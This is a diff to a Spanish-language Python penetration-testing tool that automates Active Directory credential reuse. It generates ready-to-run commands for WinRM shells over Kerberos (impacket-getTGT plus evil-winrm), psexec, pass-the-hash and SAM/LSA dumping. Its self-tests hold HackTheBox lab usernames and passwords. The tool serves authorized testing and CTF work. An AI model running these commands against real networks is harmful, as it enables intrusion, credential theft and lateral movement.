@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.30.1"
+__version__ = "2.30.2"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -1482,14 +1482,19 @@ def _loot_reuse_cmd(user, secret, ip, is_hash=False, note="credencial saqueada")
             f"   # {note}: reutilízala aquí y en el rango (añade -d DOMINIO, o --local-auth si es cuenta local)")
 
 
-def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False):
+def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False, domain=None, dc_host=None):
     """Comando CONCRETO para USAR una credencial VÁLIDA ya confirmada, según el protocolo `np`.
     Es el paso que quick_wins debe enseñar junto al hallazgo 'credencial válida/aportada/del
     spray', en vez de los primeros-N del pool (que mezclan pasos de otros hallazgos). Respeta
     --hide-secrets vía _sec_disp/_url_sec. `use_krb`: la credencial solo autenticó por Kerberos
-    (NTLM restringido en el DC, ver _kerberos_fallback) — evil-winrm no soporta Kerberos
-    limpiamente, así que WinRM cae a 'nxc winrm … -k' (enumeración) en vez de shell interactiva;
-    el resto de protocolos de _NTLM_RESTRICTED_PROTOS añaden '-k'. Puro → testeable sin red."""
+    (NTLM restringido en el DC, ver _kerberos_fallback) — el resto de protocolos de
+    _NTLM_RESTRICTED_PROTOS añaden '-k'. WinRM es aparte: nxc NO sabe hablar Kerberos por WinRM
+    (ver _winrm_ntlm_only_indeterminate — 'nxc winrm … -k' fallaría SIEMPRE con 'only support
+    NTLM', así que sugerirlo sería un next-step roto), pero evil-winrm SÍ, vía ticket (no hay flujo
+    de contraseña propio): impacket-getTGT saca el TGT y evil-winrm lo usa con '-K ccache -r REALM'
+    (confirmado en vivo, HTB Voleur, con 'svc_winrm' — y el reloj desincronizado puede tumbar el
+    AS-REQ con KRB_AP_ERR_SKEW: 'sudo ntpdate' antes lo arregla, igual que en
+    _nxc_kerberos_retry_cmd). Puro → testeable sin red."""
     u = user or "USER"
     uq = shlex.quote(u)
     sec = _sec_disp(secret, is_hash=is_hash)        # para '-p' / '-H' con máscara
@@ -1498,8 +1503,14 @@ def _cred_use_cmd(np, ip, user, secret, is_hash=False, port=None, use_krb=False)
     if np == "winrm":
         auth = f"-H {hv}" if is_hash else f"-p {sec}"
         if use_krb:
-            return (f"nxc winrm {ip} -u {uq} {auth} -k   # evil-winrm no soporta Kerberos limpiamente; "
-                    "esto confirma el acceso por WinRM (NTLM restringido en el DC)")
+            dom = domain or "DOMINIO"
+            target = dc_host or ip
+            tgt_cmd = (f"impacket-getTGT {dom}/{uq} -hashes :{hv}" if is_hash
+                       else f"impacket-getTGT {dom}/{uq}:{_url_sec(secret)}")
+            return (f"{tgt_cmd}   # si falla con KRB_AP_ERR_SKEW (reloj desincronizado): sudo ntpdate {ip}\n"
+                    f"export KRB5CCNAME={u}.ccache\n"
+                    f"evil-winrm -i {target} -u {uq} -r {dom.upper()} -K {u}.ccache   # shell por WinRM vía "
+                    "Kerberos (NTLM restringido en el DC; nxc winrm NO sabe hablar Kerberos, usa el ticket)")
         return f"evil-winrm -i {ip} -u {uq} {auth}   # shell interactiva por WinRM con la credencial confirmada"
     if np == "smb":
         if use_krb:
@@ -3213,6 +3224,25 @@ def _ntlm_restricted_indeterminate(np, out):
     (STATUS_NOT_SUPPORTED), no un rechazo real de la credencial? Solo en los protocolos donde nxc
     negocia NTLM por defecto (Kerberos no pasa por aquí). Puro → testeable sin red."""
     return np in _NTLM_RESTRICTED_PROTOS and bool(_NTLM_NOT_SUPPORTED_RE.search(out or ""))
+
+
+# WinRM es un caso APARTE del NTLM-restringido de arriba: el propio módulo WinRM de nxc/netexec
+# NO SABE HABLAR KERBEROS (no es el DC quien lo bloquea, es una limitación del cliente) — su
+# propia salida lo dice: 'This may indicate NTLM is not supported and nxc / winrm only support
+# NTLM currently' (operator-reported en vivo, HTB Voleur: «svc_ldap»/«svc_iis» YA confirmadas
+# válidas por Kerberos vía LDAP/SMB fallaban por WinRM con ESTE mensaje, no con
+# STATUS_NOT_SUPPORTED — _ntlm_restricted_indeterminate no lo detecta, así que antes esto pasaba
+# en SILENCIO: ni Kerberos-fallback ni hallazgo alguno, un simple intento fallido más). No tiene
+# sentido reintentar con '-k' aquí (el propio texto ya dice que el módulo no lo soporta), así que
+# NO entra en _kerberos_fallback — solo se avisa de que el fallo NO es prueba de que la
+# credencial esté mal.
+_WINRM_NTLM_ONLY_RE = re.compile(r"only support NTLM", re.I)
+
+
+def _winrm_ntlm_only_indeterminate(np, out):
+    """¿Esta salida de nxc es la limitación propia del módulo WinRM (solo NTLM, sin Kerberos),
+    no un rechazo real de la credencial? Puro → testeable sin red."""
+    return np == "winrm" and bool(_WINRM_NTLM_ONLY_RE.search(out or ""))
 
 
 def _nxc_kerberos_retry_cmd(nxc, np, ip, user, secret, is_hash, domain):
@@ -17136,6 +17166,18 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                             "security: Restrict NTLM'), que solo acepta Kerberos (nxc negocia NTLM por defecto salvo "
                             "que se pida '-k')."))
                         res["next"].append(_nxc_kerberos_retry_cmd(nxc, np, ip, u, secret, ch, domain))
+                if not (ok or pwn) and _winrm_ntlm_only_indeterminate(np, safe_out):
+                    # Mismo aviso que provided_creds_check (ver _winrm_ntlm_only_indeterminate):
+                    # limitación del propio nxc (su módulo WinRM no habla Kerberos), no un rechazo
+                    # real de la credencial — un solo aviso por protocolo, texto fijo sin credencial.
+                    _winrm_ntlm_only_f = (
+                        "WINRM: nxc no pudo autenticar ninguna credencial reutilizada — su módulo WinRM "
+                        "SOLO soporta NTLM (no Kerberos); si el DC tiene NTLM restringido ('Network "
+                        "security: Restrict NTLM'), esto falla SIEMPRE con nxc, sea la credencial válida "
+                        "o no. NO las des por inválidas solo por esto, sobre todo si ya se confirmaron "
+                        "válidas por otro protocolo (LDAP/SMB) vía Kerberos.")
+                    if not any(t == _winrm_ntlm_only_f for _s, t in res["findings"]):
+                        res["findings"].append(("media", _winrm_ntlm_only_f))
                 if not (ok or pwn):
                     continue
                 progressed = True
@@ -17147,14 +17189,16 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                     # Mismo fix que la rama `elif` de abajo y que provided_creds: el admin (Pwn3d!)
                     # lleva SU comando vinculado (_attach_cmd con ESTA credencial reutilizada), para
                     # que quick_wins no injerte el de otra credencial del mismo protocolo.
-                    _attach_cmd(res, _reusepwn_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port, use_krb=use_krb)])
+                    _attach_cmd(res, _reusepwn_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port, use_krb=use_krb,
+                                                                  domain=domain, dc_host=dc_host)])
                     if np == "smb":
                         _dump_sam_lsa(res, nxc, ip, u, secret, port, dp, local_auth=local_auth, is_hash=ch, pool=cred_pool,
                                       domain=domain)
                 else:
                     _reusecred_f = f"{np.upper()}: credencial reutilizada VÁLIDA — «{cred_disp}»"
                     res["findings"].append(("alta", _reusecred_f))
-                    _attach_cmd(res, _reusecred_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port, use_krb=use_krb)])
+                    _attach_cmd(res, _reusecred_f, [_cred_use_cmd(np, ip, u, secret, is_hash=ch, port=port, use_krb=use_krb,
+                                                                   domain=domain, dc_host=dc_host)])
                 if np in ("smb", "ldap") and np not in enriched:
                     enriched.add(np)
                     _creds_enum(res, nxc, np, ip, u, secret, ch, local_auth, is_dc, port, dp, base, ad_seen, domain,
@@ -17535,6 +17579,20 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                         "security: Restrict NTLM'), que solo acepta Kerberos (nxc negocia NTLM por defecto salvo "
                         "que se pida '-k')."))
                     res["next"].append(_nxc_kerberos_retry_cmd(nxc, np, ip, u, p, is_hash, domain))
+            if not ok and _winrm_ntlm_only_indeterminate(np, out):
+                # Limitación del propio nxc (no del DC, ver _winrm_ntlm_only_indeterminate): su
+                # módulo WinRM no sabe hablar Kerberos, así que esto falla SIEMPRE con nxc si el DC
+                # tiene NTLM restringido — sea la credencial válida o no. Un solo aviso por
+                # protocolo (texto fijo, sin la credencial): machacar el mismo con cada una de las
+                # probadas no aporta nada nuevo.
+                _winrm_ntlm_only_f = (
+                    "WINRM: nxc no pudo autenticar ninguna credencial aportada — su módulo WinRM SOLO "
+                    "soporta NTLM (no Kerberos); si el DC tiene NTLM restringido ('Network security: "
+                    "Restrict NTLM'), esto falla SIEMPRE con nxc, sea la credencial válida o no. NO las "
+                    "des por inválidas solo por esto, sobre todo si ya se confirmaron válidas por otro "
+                    "protocolo (LDAP/SMB) vía Kerberos.")
+                if not any(t == _winrm_ntlm_only_f for _s, t in res["findings"]):
+                    res["findings"].append(("media", _winrm_ntlm_only_f))
             pwn = bool(re.search(r"\(Pwn3d!\)", out))
             tried.add((u, p, is_hash, np))
             if ok or pwn:   # credencial válida → al pool de retroalimentación
@@ -17550,14 +17608,16 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                 # visto en vivo (tombwatcher): Pwn3d! por WINRM con «john:1234» pero el evil-winrm del
                 # quick win salía con «henry» (la credencial aportada inicial, rellenada en el
                 # footprint anónimo por _fill_cred_placeholder). Igual que la rama `elif ok`.
-                _attach_cmd(res, _provpwn_f, [_cred_use_cmd(np, ip, u, p, is_hash=is_hash, port=port, use_krb=use_krb)])
+                _attach_cmd(res, _provpwn_f, [_cred_use_cmd(np, ip, u, p, is_hash=is_hash, port=port, use_krb=use_krb,
+                                                             domain=domain, dc_host=dc_host)])
                 if np == "smb":
                     _dump_sam_lsa(res, nxc, ip, u, p, port, dp, local_auth=local_auth, is_hash=is_hash, pool=cred_pool,
                                   domain=domain)
             elif ok:
                 _provcred_f = f"{np.upper()}: credencial aportada válida — «{masked}»"
                 res["findings"].append(("alta", _provcred_f))
-                _attach_cmd(res, _provcred_f, [_cred_use_cmd(np, ip, u, p, is_hash=is_hash, port=port, use_krb=use_krb)])
+                _attach_cmd(res, _provcred_f, [_cred_use_cmd(np, ip, u, p, is_hash=is_hash, port=port, use_krb=use_krb,
+                                                              domain=domain, dc_host=dc_host)])
             # Credencial VÁLIDA → enumeración de SOLO LECTURA CON ella (shares/usuarios/grupos/
             # roasting), que es justo lo que el operador espera de -u/-p/-H. 1 vez por protocolo.
             if (ok or pwn) and np in ("smb", "ldap") and np not in enriched:
@@ -21130,6 +21190,17 @@ def selftest():
     assert _ntlm_restricted_indeterminate("rdp", "STATUS_NOT_SUPPORTED") is False   # RDP no pasa por aquí
     assert _ntlm_restricted_indeterminate("ldap", "STATUS_NOT_SUPPORTED") is True
     assert _ntlm_restricted_indeterminate("smb", "") is False
+    # _winrm_ntlm_only_indeterminate: caso APARTE, confirmado en vivo (HTB Voleur) — el módulo
+    # WinRM de nxc no sabe hablar Kerberos (limitación del CLIENTE, no del DC) y lo dice en su
+    # propia salida, sin STATUS_NOT_SUPPORTED por ningún lado; «svc_ldap»/«svc_iis» YA
+    # confirmadas válidas por Kerberos vía LDAP/SMB fallaban así por WinRM.
+    assert _winrm_ntlm_only_indeterminate(
+        "winrm", "WINRM 10.129.232.130 5985 10.129.232.130 hostname=10.129.232.130, kerberos=False, "
+        "ipv6=False, link-local ipv6=False\nThis may indicate NTLM is not supported and nxc\n"
+        "winrm only support NTLM currently\n[-] voleur.htb\\svc_ldap:M1XyC9pW7qT5Vn") is True
+    assert _winrm_ntlm_only_indeterminate("smb", "winrm only support NTLM currently") is False   # solo WinRM
+    assert _winrm_ntlm_only_indeterminate("winrm", "STATUS_LOGON_FAILURE") is False   # rechazo normal
+    assert _winrm_ntlm_only_indeterminate("winrm", "") is False
     _krb_retry = _nxc_kerberos_retry_cmd("nxc", "smb", "10.129.232.130", "ryan.naylor",
                                           "HollowOct31Nyt", False, "voleur.htb")
     assert "/etc/krb5.conf" in _krb_retry and "default_realm = VOLEUR.HTB" in _krb_retry, _krb_retry
@@ -23630,6 +23701,20 @@ def selftest():
     # _cred_use_cmd: USO de una credencial VÁLIDA según protocolo — forma correcta por servicio.
     assert _cred_use_cmd("winrm", "10.0.0.1", "admin", "P@ss").startswith("evil-winrm -i 10.0.0.1 -u admin -p P@ss")
     assert _cred_use_cmd("winrm", "10.0.0.1", "admin", "aabbcc", is_hash=True).startswith("evil-winrm -i 10.0.0.1 -u admin -H aabbcc")
+    # _cred_use_cmd(use_krb=True, winrm): nxc winrm NO sabe hablar Kerberos (ver
+    # _winrm_ntlm_only_indeterminate) — sugerir 'nxc winrm … -k' sería un next-step roto (SIEMPRE
+    # falla con 'only support NTLM'). evil-winrm SÍ, vía ticket (confirmado en vivo, HTB Voleur):
+    # impacket-getTGT + KRB5CCNAME + evil-winrm -K ccache -r REALM.
+    _wkrb = _cred_use_cmd("winrm", "10.129.232.130", "svc_winrm", "AFireInsidedeOzarctica980219afi",
+                          use_krb=True, domain="voleur.htb", dc_host="dc.voleur.htb")
+    assert "impacket-getTGT voleur.htb/svc_winrm:AFireInsidedeOzarctica980219afi" in _wkrb, _wkrb
+    assert "export KRB5CCNAME=svc_winrm.ccache" in _wkrb, _wkrb
+    assert "evil-winrm -i dc.voleur.htb -u svc_winrm -r VOLEUR.HTB -K svc_winrm.ccache" in _wkrb, _wkrb
+    assert _wkrb.startswith("impacket-getTGT"), _wkrb   # ya NO es 'nxc winrm … -k' (comando roto, ver arriba)
+    _wkrb_h = _cred_use_cmd("winrm", "10.0.0.1", "adm", "aabbcc", is_hash=True, use_krb=True, domain="x.local")
+    assert "impacket-getTGT x.local/adm -hashes :aabbcc" in _wkrb_h, _wkrb_h
+    _wkrb_noip = _cred_use_cmd("winrm", "10.0.0.1", "adm", "pw", use_krb=True)   # sin domain/dc_host: placeholders
+    assert "impacket-getTGT DOMINIO/adm:pw" in _wkrb_noip and "-i 10.0.0.1 " in _wkrb_noip, _wkrb_noip
     assert _cred_use_cmd("ssh", "10.0.0.1", "bob", "x", port=2222).startswith("ssh bob@10.0.0.1 -p 2222")
     assert "xfreerdp" in _cred_use_cmd("rdp", "10.0.0.1", "bob", "x")
     assert _cred_use_cmd("smb", "10.0.0.1", "adm", "pw").startswith("impacket-psexec adm:pw@10.0.0.1")
@@ -27474,6 +27559,29 @@ def selftest():
     # Exactamente la MISMA entrada repetida (misma credencial re-probada) no se duplica.
     _mcp_dup = _merge_creds_provided_footprint(_mcp_old, dict(_mcp_old))
     assert len(_mcp_dup["findings"]) == 1 and len(_mcp_dup["steps"]) == 1
+    # Bug real (HTB Voleur, --resume justo tras actualizar palantir v2.30.0→v2.30.1): la MISMA
+    # credencial («svc_winrm») reprobada este run, pero el texto del hallazgo NUEVO es distinto
+    # del VIEJO (la redacción del rechazo STATUS_NOT_SUPPORTED cambió entre versiones) — antes
+    # _norm_finding_key no lo pillaba (el texto entero difiere, no solo un "(cred X)") y el
+    # hallazgo VIEJO sobrevivía JUNTO al nuevo, mostrando dos versiones contradictorias del MISMO
+    # intento. _finding_cred_users debe reconocer que ambos hablan de «svc_winrm» y descartar
+    # el de OLD aunque el texto no coincida en absoluto.
+    _krbv_old = {"proto": "reuse-ldap", "title": "x", "ports": [389], "steps": [], "missing": [], "next": [],
+                 "findings": [["media", "LDAP: nxc rechazó la credencial aportada «svc_winrm:AFire...» con "
+                                        "STATUS_NOT_SUPPORTED — NO la des por inválida: suele indicar NTLM "
+                                        "restringido/deshabilitado en el DC."]]}
+    _krbv_new = {"proto": "reuse-ldap", "title": "x", "ports": [389], "steps": [], "missing": [], "next": [],
+                 "findings": [("media", "LDAP: nxc rechazó la credencial aportada «svc_winrm:AFire...» con "
+                                        "STATUS_NOT_SUPPORTED, y el reintento automático por Kerberos TAMBIÉN "
+                                        "la rechazó — ya no es solo NTLM restringido.")]}
+    _krbv = _merge_creds_provided_footprint(_krbv_old, _krbv_new)
+    assert len(_krbv["findings"]) == 1, _krbv["findings"]              # el viejo NO sobrevive junto al nuevo
+    assert "TAMBIÉN la rechazó" in _krbv["findings"][0][1], _krbv["findings"]   # se queda el nuevo (más reciente)
+    # pero una credencial DISTINTA no retesteada este run (texto totalmente distinto, sin «user»
+    # en común con NEW) sigue conservándose tal cual — el fix no debe volverse una purga general.
+    _krbv_old2 = {"findings": [["info", "LDAP base DN: DC=voleur,DC=htb"]]}
+    _krbv2 = _merge_creds_provided_footprint(_krbv_old2, _krbv_new)
+    assert len(_krbv2["findings"]) == 2, _krbv2["findings"]
 
     # _norm_finding_key + dedup de nivel-dominio en la fusión: un hallazgo "(cred X)" (noPac,
     # Domain Admins, MAQ, sin bloqueo…) NO se duplica entre run viejo y nuevo solo porque dos
@@ -30042,6 +30150,19 @@ def _norm_finding_key(f):
     return (f[0], _CRED_TAG_RE.sub("(cred)", f[1]))
 
 
+_CRED_QUOTE_RE = re.compile(r"«([^»]+)»")
+
+
+def _finding_cred_users(f):
+    """Usuarios citados entre «…» en un hallazgo per-credencial («user» o «user:secreto» — dos
+    formatos distintos según el mensaje, p. ej. 'SÍ es credencial VÁLIDA' solo cita «user», pero
+    'credencial aportada válida'/el rechazo STATUS_NOT_SUPPORTED citan «user:secreto»), SIN la
+    parte de contraseña/hash — para poder reconocer que dos hallazgos hablan de la MISMA
+    credencial aunque el texto que la rodea (y lo que va tras los dos puntos) sea distinto.
+    Puro → testeable sin red."""
+    return {tok.split(":", 1)[0] for tok in _CRED_QUOTE_RE.findall(f[1])}
+
+
 def _merge_creds_provided_footprint(old, new):
     """Combina el footprint-dict de credenciales aportadas (Fase 5d, proto 'reuse-*'/'creds-*')
     de un --resume ANTERIOR con el de ESTE run para el MISMO protocolo — ACUMULA en vez de
@@ -30063,11 +30184,25 @@ def _merge_creds_provided_footprint(old, new):
     # del dominio, política…) no se duplique solo porque dos credenciales distintas lo confirmaron
     # en runs distintos — es una propiedad del dominio/DC, no de la credencial. Los hallazgos
     # GENUINAMENTE por-credencial ("credencial aportada válida — «X:pass»", Pwn3d!) NO llevan
-    # "(cred X)" (la credencial va en «X:...»), así que no se colapsan. Se queda el de NEW (más
-    # reciente); se descarta el de OLD que normaliza a lo mismo.
+    # "(cred X)" (la credencial va en «X:...»), así que no se colapsan por texto igual. Se queda
+    # el de NEW (más reciente); se descarta el de OLD que normaliza a lo mismo.
+    #
+    # PERO el texto exacto de un hallazgo per-credencial puede CAMBIAR de una versión de palantir
+    # a otra (p. ej. v2.30.0→v2.30.1 cambió la redacción del rechazo STATUS_NOT_SUPPORTED) sin que
+    # la credencial deje de ser la MISMA — bug real visto en vivo (HTB Voleur, --resume con
+    # «svc_winrm» recién actualizado a v2.30.1): el hallazgo VIEJO (texto de v2.30.0, cargado del
+    # findings.json de antes) sobrevivía intacto JUNTO al NUEVO (texto de v2.30.1, recién
+    # calculado), mostrando dos versiones contradictorias del MISMO intento como si fueran dos
+    # hallazgos distintos. _norm_finding_key no lo pillaba (el texto entero difiere, no solo un
+    # "(cred X)"). Por eso aquí además se descarta cualquier hallazgo de OLD que cite (entre
+    # «…») el MISMO usuario que algún hallazgo de NEW: si ESTE run ya volvió a analizar esa
+    # credencial para este protocolo, su análisis anterior queda superado entero, sea cual sea
+    # el texto exacto con el que se redactó la vez pasada.
+    new_cred_users = set().union(*(_finding_cred_users(f) for f in new.get("findings", [])))
     seen_find = {_norm_finding_key(f) for f in new.get("findings", [])}
     merged["findings"] = list(new.get("findings", [])) + [
-        f for f in old.get("findings", []) if _norm_finding_key(f) not in seen_find]
+        f for f in old.get("findings", [])
+        if _norm_finding_key(f) not in seen_find and not (_finding_cred_users(f) & new_cred_users)]
     seen_next = set(new.get("next", []))
     merged["next"] = list(new.get("next", [])) + [n for n in old.get("next", []) if n not in seen_next]
     merged["missing"] = sorted(set(old.get("missing", [])) | set(new.get("missing", [])))
